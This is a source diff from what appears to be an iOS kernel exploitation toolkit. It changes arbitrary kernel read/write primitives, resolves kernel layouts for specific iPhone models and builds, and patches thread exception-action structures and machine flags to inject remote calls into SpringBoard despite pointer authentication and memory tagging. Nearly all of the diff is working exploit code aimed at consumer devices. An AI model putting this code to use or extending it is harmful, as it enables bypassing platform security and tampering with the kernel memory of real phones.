@@ -4,6 +4,8 @@
 // LICENSE-Terminus-GPL-3.0.txt in Cyanide/terminus.
 
 #import "duo_milestone.h"
+#import "krw_private.h"
+#import "rc_layout.h"
 #import "../../../kexploit/terminus_backend.h"
 
 #import "offsets_24a94425.h"
@@ -136,15 +138,27 @@ static BOOL RCIsOldKernelVALayout(void) {
         target == KRWDuoRemoteCallTarget24A446H17Phone17_5 ||
         target == KRWDuoRemoteCallTarget24A446H17Phone17_1 ||
         target == KRWDuoRemoteCallTarget24A446H18Phone14 ||
+        target == KRWDuoRemoteCallTarget24A446H13Phone13_3 ||
         target == KRWDuoRemoteCallTarget24A446Phone15 ||
         target == KRWDuoRemoteCallTarget24A446Phone14Pro ||
         target == KRWDuoRemoteCallTarget24B156A13;
 }
+// Upstream derives the VA width from the live kernel base. Prefer that
+// resolved answer; the static target check above remains a fallback for probes
+// that run before the dynamic layout has been resolved.
+static uint32_t RCResolvedVABits(void) {
+    const RCDemoLayout *layout = RCDemoCurrentLayout();
+    if (layout && (layout->kernel_va_bits == 39 ||
+                   layout->kernel_va_bits == 42)) {
+        return layout->kernel_va_bits;
+    }
+    return RCIsOldKernelVALayout() ? 39 : 42;
+}
 static uint64_t RCVAMask(void) {
-    return RCIsOldKernelVALayout() ? 0x7fffffffffULL : kDuoVAMask;
+    return RCResolvedVABits() == 39 ? 0x7fffffffffULL : kDuoVAMask;
 }
 static uint64_t RCVASign(void) {
-    return RCIsOldKernelVALayout() ? 0x4000000000ULL : kDuoVASign;
+    return RCResolvedVABits() == 39 ? 0x4000000000ULL : kDuoVASign;
 }
 
 enum {
@@ -622,9 +636,14 @@ static BOOL RCWrite64(uint64_t address, uint64_t value,
             workerError.localizedDescription ?: @"unknown"]);
         return NO;
     }
-    int status = krw_kwrite64_observed(address, value);
-    if (status == KRWStatusNotReady)
+    int status;
+    if (krw_uses_socket_carrier()) {
         status = krw_kwrite64_exact(address, value);
+    } else {
+        status = krw_kwrite64_observed(address, value);
+        if (status == KRWStatusNotReady)
+            status = krw_kwrite64_exact(address, value);
+    }
     if (status == KRWStatusOK) return YES;
     if (error) {
         *error = RCError(status, [NSString stringWithFormat:
@@ -645,7 +664,9 @@ static BOOL RCWriteMonotonicMax64(uint64_t address, uint64_t value,
             workerError.localizedDescription ?: @"unknown"]);
         return NO;
     }
-    int status = krw_kmax64(address, value);
+    int status = krw_uses_socket_carrier() ?
+        krw_kwrite64_exact(address, value) :
+        krw_kmax64(address, value);
     if (status == KRWStatusOK) return YES;
     if (error) {
         *error = RCError(status, [NSString stringWithFormat:
@@ -700,19 +721,7 @@ static BOOL RCIsKernelPointer(uint64_t value) {
 
 /* iPhone18,x / iPhone19,x and iPad17,x+ tag kernel heap memory (MTE). */
 static BOOL RCKernelUsesMTE(void) {
-    static dispatch_once_t once;
-    static BOOL usesMTE;
-    dispatch_once(&once, ^{
-        char machine[64] = {0};
-        size_t size = sizeof(machine);
-        if (sysctlbyname("hw.machine", machine, &size, NULL, 0) != 0) return;
-        if (strncmp(machine, "iPhone", 6) == 0) {
-            usesMTE = atoi(machine + 6) >= 18;
-        } else if (strncmp(machine, "iPad", 4) == 0) {
-            usesMTE = atoi(machine + 4) >= 17;
-        }
-    });
-    return usesMTE;
+    return RCResolvedVABits() == 42;
 }
 
 /* On MTE kernels a heap pointer keeps its logical tag in bits 59:56. Raw
@@ -780,6 +789,53 @@ static BOOL RCReadPointer(uint64_t address, uint64_t *value,
 }
 
 /*
+ * thread_ro points at an allocated array of exception_action objects. XNU
+ * keeps that array for the thread's lifetime, even after a null-port update.
+ * Each selected mask bit chooses one entry. The exact kernel resolver supplies
+ * the entry size in bytes, and the first 8-byte field is the signed port
+ * pointer. A cleared entry has a raw zero port. Preserve a 42-bit allocation
+ * tag on the array address when the socket worker reads those fields.
+ */
+static BOOL RCExceptionActionPortsAreClear(
+    uint64_t rawActions, exception_mask_t masks, uint32_t actionSize,
+    BOOL *portsClear, NSError **error, NSString *label) {
+    if (!portsClear) {
+        if (error) *error = RCError(170,
+            @"missing exception-action state output");
+        return NO;
+    }
+    *portsClear = NO;
+    if (rawActions == 0) {
+        *portsClear = YES;
+        return YES;
+    }
+    uint64_t actions = RCPointerForAccess(rawActions);
+    if (!RCIsKernelPointer(actions) || actionSize < sizeof(uint64_t) ||
+        actionSize > 0x80 || (actionSize & 7u)) {
+        if (error) *error = RCError(170, [NSString stringWithFormat:
+            @"%@ has an invalid action array or entry size", label]);
+        return NO;
+    }
+    for (unsigned type = 1; type < 32; ++type) {
+        if (!(masks & (UINT32_C(1) << type))) continue;
+        uint64_t port = 0;
+        uint64_t offset = (uint64_t)type * actionSize;
+        uint64_t address = 0;
+        if (__builtin_add_overflow(actions, offset, &address) ||
+            !RCRead64(address, &port, error,
+                      [NSString stringWithFormat:
+                          @"%@ action[%u] port", label, type])) {
+            if (error && !*error) *error = RCError(170,
+                @"exception-action address overflow");
+            return NO;
+        }
+        if (port != 0) return YES;
+    }
+    *portsClear = YES;
+    return YES;
+}
+
+/*
  * A13 / 24B156 TRO slot.  The working A13 legacy RemoteCall walks the blocked
  * syscall thread's saved frame chain for the lck_mtx_lock return address and
  * patches the spilled X27 at fp-0x48.  The 24B156 legacy source also records
@@ -838,13 +894,14 @@ static krw_log_block_t gRCProcFindLogger;
  * proc + proc_task form the rest of the RemoteCall code uses.
  */
 static void RCDeriveProcTaskOffset(uint64_t proc) {
-    /* iPhone14,2 (Terminus PR #22), iPhone15,4 (PR #51) and the iPhone 14 Pro
-     * models also ship proc_task = 0. */
+    /* iPhone14,2 (Terminus PR #22), iPhone15,4 (PR #51), the iPhone 14 Pro
+     * models and the A14/H13 row also ship proc_task = 0. */
     KRWDuoRemoteCallTarget target = KRWDuoRemoteCallCurrentTarget();
     if ((target != KRWDuoRemoteCallTarget24A446H18Phone16 &&
          target != KRWDuoRemoteCallTarget24A446H18Phone14 &&
          target != KRWDuoRemoteCallTarget24A446Phone15 &&
-         target != KRWDuoRemoteCallTarget24A446Phone14Pro) ||
+         target != KRWDuoRemoteCallTarget24A446Phone14Pro &&
+         target != KRWDuoRemoteCallTarget24A446H13Phone13_3) ||
         TerminusResolvedProcTaskOffset != 0 || !RCIsKernelPointer(proc)) {
         return;
     }
@@ -6545,10 +6602,6 @@ BOOL krw_duo_port_probe(krw_log_block_t logger, NSError **error) {
         return NO;
     }
     KRWInfo info = krw_info();
-    if (!(info.capabilities & KRWCapabilityArbitraryMappedRead)) {
-        if (error) *error = RCError(3, @"mapped kernel read unavailable");
-        return NO;
-    }
     pid_t pid = RCTargetPIDFromArguments();
     if (pid < 0) {
         if (error) *error = RCError(27,
@@ -6850,10 +6903,6 @@ BOOL krw_duo_ipc_pac_compare(krw_log_block_t logger, NSError **error) {
         return NO;
     }
     KRWInfo info = krw_info();
-    if (!(info.capabilities & KRWCapabilityArbitraryMappedRead)) {
-        if (error) *error = RCError(3, @"mapped kernel read unavailable");
-        return NO;
-    }
     uint64_t proc = 0;
     if (!RCResolveProcByPID(getpid(), info.kernelSlide, &proc, error))
         return NO;
@@ -7672,6 +7721,109 @@ cleanup:
         }
     }
     return success;
+}
+
+// Normal successful session end: run the same kernel exception-port API with
+// a null port, then prove XNU retired the live action. The captured targetTro
+// may have been replaced by thread_set_exception_ports, so every object used
+// here is re-read from the live thread and validated first.
+static BOOL RCClearTargetExceptionAction(
+    uint64_t selfTask, uint64_t targetProc, uint64_t targetTask,
+    uint64_t targetThread, uint32_t targetCtid,
+    mach_port_t dummyThreadMach, uint64_t dummyThread,
+    exception_mask_t masks, krw_log_block_t logger, NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (!MACH_PORT_VALID(dummyThreadMach) || !dummyThread) {
+        if (error) *error = RCError(170,
+            @"handler clear requires the live dummy thread port");
+        return NO;
+    }
+    uint64_t liveTargetTro = 0, liveDummyTro = 0;
+    uint64_t liveOwner = 0, liveProc = 0, liveTask = 0;
+    uint64_t liveActions = 0;
+    if (!RCReadPointer(targetThread + o->thread_t_tro, &liveTargetTro,
+                       error, @"live target thread_ro for handler clear") ||
+        !RCReadPointer(dummyThread + o->thread_t_tro, &liveDummyTro,
+                       error, @"live dummy thread_ro for handler clear") ||
+        !RCReadPointer(liveTargetTro + o->thread_ro_owner, &liveOwner,
+                       error, @"live thread_ro owner") ||
+        !RCReadPointer(liveTargetTro + o->thread_ro_proc, &liveProc,
+                       error, @"live thread_ro proc") ||
+        !RCReadPointer(liveTargetTro + o->thread_ro_task, &liveTask,
+                       error, @"live thread_ro task") ||
+        !RCRead64(liveTargetTro + o->thread_ro_exc_actions, &liveActions,
+                  error, @"live thread_ro exception actions") ||
+        liveOwner != targetThread || liveProc != targetProc ||
+        liveTask != targetTask) {
+        if (error && !*error) *error = RCError(170,
+            @"live target thread_ro did not match before handler clear");
+        return NO;
+    }
+    if (liveActions != 0) {
+        BOOL clearMayHaveChanged = NO;
+        BOOL clearDummyMutexSafe = YES;
+        RCLog(logger,
+            @"RC DUO HANDLER clear begin tro=0x%016llx actions=0x%016llx",
+            liveTargetTro, liveActions);
+        if (!RCSetExceptionPortWithTRODance(
+                selfTask, targetTask, targetThread, liveTargetTro,
+                targetCtid, dummyThreadMach, dummyThread, liveDummyTro,
+                masks, MACH_PORT_NULL,
+                EXCEPTION_STATE | MACH_EXCEPTION_CODES,
+                ARM_THREAD_STATE64, NULL,
+                &clearMayHaveChanged, &clearDummyMutexSafe, NULL,
+                logger, error)) {
+            if (!clearDummyMutexSafe && error && !*error) {
+                *error = RCError(170,
+                    @"handler-clear dummy mutex was not released");
+            }
+            return NO;
+        }
+        if (!clearDummyMutexSafe) {
+            if (error && !*error) *error = RCError(170,
+                @"handler-clear dummy mutex was not released");
+            return NO;
+        }
+        if (!RCQuiesceTransport(kRCDuoHelperTransportTimeoutMs,
+                                logger, error, @"post-handler-clear")) {
+            return NO;
+        }
+        RCLog(logger,
+            @"RC DUO HANDLER null_port=1 changed=%d tro=0x%016llx",
+            clearMayHaveChanged, liveTargetTro);
+    }
+    uint64_t clearedTro = 0, clearedOwner = 0;
+    uint64_t clearedProc = 0, clearedTask = 0, clearedActions = 0;
+    if (!RCReadPointer(targetThread + o->thread_t_tro, &clearedTro,
+                       error, @"cleared target thread_ro") ||
+        !RCReadPointer(clearedTro + o->thread_ro_owner, &clearedOwner,
+                       error, @"cleared thread_ro owner") ||
+        !RCReadPointer(clearedTro + o->thread_ro_proc, &clearedProc,
+                       error, @"cleared thread_ro proc") ||
+        !RCReadPointer(clearedTro + o->thread_ro_task, &clearedTask,
+                       error, @"cleared thread_ro task") ||
+        !RCRead64(clearedTro + o->thread_ro_exc_actions, &clearedActions,
+                  error, @"cleared thread_ro exception actions") ||
+        clearedOwner != targetThread || clearedProc != targetProc ||
+        clearedTask != targetTask) {
+        if (error && !*error) *error = RCError(170,
+            @"target thread_ro did not match after handler clear");
+        return NO;
+    }
+    BOOL clearedActionPorts = NO;
+    if (!RCExceptionActionPortsAreClear(
+            clearedActions, masks, o->exception_action_size,
+            &clearedActionPorts, error,
+            @"cleared target exception actions") ||
+        !clearedActionPorts) {
+        if (error && !*error) *error = RCError(170,
+            @"target exception-action ports did not clear through XNU");
+        return NO;
+    }
+    RCLog(logger,
+        @"RC DUO HANDLER cleared=1 tro=0x%016llx actions=0x%016llx selected_ports=0",
+        clearedTro, clearedActions);
+    return YES;
 }
 
 BOOL krw_duo_owned_helper_probe(RCDuoWorkerIO *io,
@@ -11478,10 +11630,34 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             @"Duo RemoteCall requires an authenticated worker I/O session on this boot");
         return NO;
     }
-    if (!(info.capabilities & KRWCapabilityArbitraryMappedRead) ||
-        !(info.capabilities & KRWCapabilityArbitraryMappedWrite)) {
-        if (error) *error = RCError(3, @"mapped kernel read/write unavailable");
-        return NO;
+    // The new KRW core always provides mapped kernel read/write.
+
+    // Upstream's dynamic resolver proves the live process/task/thread/IPC
+    // relationships from the kernelcache-derived PID-hash descriptor. On a
+    // 42-bit kernel RemoteCall must be Duo and must stay on the socket carrier:
+    // opening the old ANE bulk overlay can change an MTE tag before use.
+    NSString *layoutError = nil;
+    const BOOL kernel42 = (info.kernelBase >> 40) != 0xffffff;
+    if (!RCDemoResolveTarget(&layoutError)) {
+        if (kernel42) {
+            if (error) *error = RCError(69, [NSString stringWithFormat:
+                @"live RemoteCall layout did not resolve: %@",
+                layoutError ?: @"unknown error"]);
+            return NO;
+        }
+        RCLog(logger, @"RC DUO dynamic layout unavailable on 39-bit: %@",
+              layoutError ?: @"unknown error");
+    } else if (kernel42) {
+        if (RCDemoCurrentTarget() != RCDemoTargetDuo) {
+            if (error) *error = RCError(69,
+                @"42-bit RemoteCall did not resolve to the Duo layout");
+            return NO;
+        }
+        if (!krw_uses_socket_carrier()) {
+            if (error) *error = RCError(69,
+                @"42-bit RemoteCall requires the active socket carrier");
+            return NO;
+        }
     }
 
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
@@ -11505,6 +11681,9 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     uint64_t machInfoAddress = 0, codeAddress = 0, astWordAddress = 0;
     uint64_t guardCode = 0, machInfo = RCOSReasonGuard;
     uint64_t astBit = 0, astWord = 0;
+    exception_mask_t masks = EXC_MASK_GUARD | EXC_MASK_BAD_ACCESS |
+        EXC_MASK_BAD_INSTRUCTION | EXC_MASK_BREAKPOINT | EXC_MASK_ARITHMETIC;
+    BOOL inheritedStaleActions = NO;
     BOOL actionsMayBeInstalled = NO;
     BOOL dummyMutexSafe = YES;
     BOOL guardPatched = NO, guardFieldsPatched = NO;
@@ -11690,21 +11869,34 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
             @"SpringBoard target-thread snapshot did not match");
         goto cleanup;
     }
-    if (originalActionsPointer != 0 &&
+    BOOL originalActionPortsClear = YES;
+    if (o->exception_action_size >= sizeof(uint64_t)) {
+        if (!RCExceptionActionPortsAreClear(
+                originalActionsPointer, masks, o->exception_action_size,
+                &originalActionPortsClear, &operationError,
+                @"original target exception actions")) goto cleanup;
+    } else if (originalActionsPointer != 0) {
+        originalActionPortsClear = NO;
+    }
+    if (!originalActionPortsClear &&
         !(targetOriginalMachineFlagsWord &
           RCArmMachineThreadDisableUserJOP)) {
         operationError = RCError(59,
             @"target thread had unrecognized pre-existing exception actions");
         goto cleanup;
     }
-    if (originalActionsPointer != 0) {
+    if (!originalActionPortsClear) {
         /* A previous RemoteCall process may have exited after restoring the
          * thread but before its null-port TRO rotation completed. The
          * persistent x1 state-mode bit is the provenance marker that lets the
          * next launch safely replace that stale action through XNU. */
+        inheritedStaleActions = YES;
         RCLog(logger,
             @"RC DUO HANDLER stale_action=0x%016llx provenance=no-ptrauth replacing=1",
             originalActionsPointer);
+    } else if (originalActionsPointer != 0) {
+        RCLog(logger,
+            @"RC DUO HANDLER allocated_actions=1 selected_ports=clear");
     }
     if ((targetRopKey | targetJopKey) == 0) {
         operationError = RCError(60, @"target PAC keys were both zero");
@@ -11923,8 +12115,6 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
         goto cleanup;
     }
 
-    exception_mask_t masks = EXC_MASK_GUARD | EXC_MASK_BAD_ACCESS |
-        EXC_MASK_BAD_INSTRUCTION | EXC_MASK_BREAKPOINT | EXC_MASK_ARITHMETIC;
     RCDuoTROPostWakePlan postWake = {
         .triggerAddress = astWordAddress,
         .triggerValue = astWord,
@@ -12260,6 +12450,49 @@ cleanup:
         } else {
             RCLog(logger,
                   @"RC DUO CLEANUP guard_restore_failed=1 reboot_required=1");
+        }
+    }
+
+    // Upstream's normal successful teardown clears the live action through
+    // XNU with a null port and verifies the selected action entries. Only fall
+    // back to the reboot latch when that proof is unavailable or fails.
+    if (actionsMayBeInstalled && success && !targetGone && !targetParked &&
+        !injectionPatched && !gRCDuoHelperQuarantined) {
+        NSError *clearError = nil;
+        if (RCClearTargetExceptionAction(
+                selfTask, targetProc, targetTask, targetThread,
+                targetCtid, dummyThreadMach, dummyThread, masks,
+                logger, &clearError)) {
+            uint64_t restoredFlags = inheritedStaleActions ?
+                targetOriginalMachineFlagsWord &
+                    ~(uint64_t)RCArmMachineThreadDisableUserJOP :
+                targetOriginalMachineFlagsWord;
+            uint64_t flagsReadback = 0;
+            NSError *flagsError = nil;
+            BOOL flagsRestored =
+                RCWrite64(targetThread + o->thread_machine_flags,
+                          restoredFlags, &flagsError,
+                          @"target machine flags restore") &&
+                RCRead64(targetThread + o->thread_machine_flags,
+                         &flagsReadback, &flagsError,
+                         @"target machine flags restore readback") &&
+                flagsReadback == restoredFlags;
+            actionsMayBeInstalled = NO;
+            if (flagsRestored) {
+                targetNoPtrauthEnabled = NO;
+                RCLog(logger,
+                    @"RC DUO HANDLER machine_flags=0x%016llx restored=1",
+                    restoredFlags);
+            } else {
+                gRCDuoCleanupRequiresReboot = YES;
+                gRCDuoCleanupRebootTargetPID = springBoardPID;
+                RCLog(logger,
+                    @"RC DUO CLEANUP machine_flags_restore_failed=%@ reboot_required=1",
+                    flagsError.localizedDescription ?: @"unknown");
+            }
+        } else {
+            RCLog(logger, @"RC DUO CLEANUP handler_clear_failed=%@",
+                  clearError.localizedDescription ?: @"unknown");
         }
     }
 
